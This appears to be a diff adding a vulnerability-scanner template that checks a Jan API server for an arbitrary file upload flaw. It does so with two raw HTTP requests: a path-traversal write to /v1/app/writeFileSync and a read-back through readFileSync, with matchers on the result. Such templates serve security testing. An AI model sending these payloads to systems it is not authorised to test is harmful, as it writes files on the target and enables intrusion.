@@ -1,0 +1,54 @@
+id: jan-file-upload
+name: Jan - Arbitrary File Upload
+author: pussycat0x
+severity: high
+description: Jan's API interface writeFileSync and appendFileSync does not filter parameters, resulting in an arbitrary file upload vulnerability.
+tags:
+- jan
+- intrusive
+- file-upload
+- vuln
+- nuclei
+references:
+- https://github.com/wy876/POC/blob/main/Jan%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E.md
+- https://github.com/HackAllSec/CVEs/blob/81e63ae5caae40be47905adae601e0c2f480190b/Jan%20Arbitrary%20File%20Upload%20vulnerability/README.md
+info:
+  imported-from: nuclei
+variables:
+  string: go6ij
+  randstr: yzIIwJHfrFpgZq2u
+requests:
+- raw:
+  - 'POST /v1/app/writeFileSync HTTP/1.1
+
+    Host: {{Host}}
+
+    contentType: application/json
+
+    Content-Type: text/plain;charset=UTF-8
+
+    Origin: {{RootURL}}
+
+
+    ["/../../../../../tmp/go6ij.txt","yzIIwJHfrFpgZq2u"]'
+  - 'POST /v1/app/readFileSync HTTP/1.1
+
+    Host: {{Host}}
+
+    contentType: application/json
+
+    Content-Type: text/plain;charset=UTF-8
+
+    Origin: {{RootURL}}
+
+
+    ["file:/../../../../../tmp/go6ij.txt","utf-8"]'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body_2, "yzIIwJHfrFpgZq2u")
+  - type: dsl
+    dsl:
+    - contains(content_type_2, "text/plain")
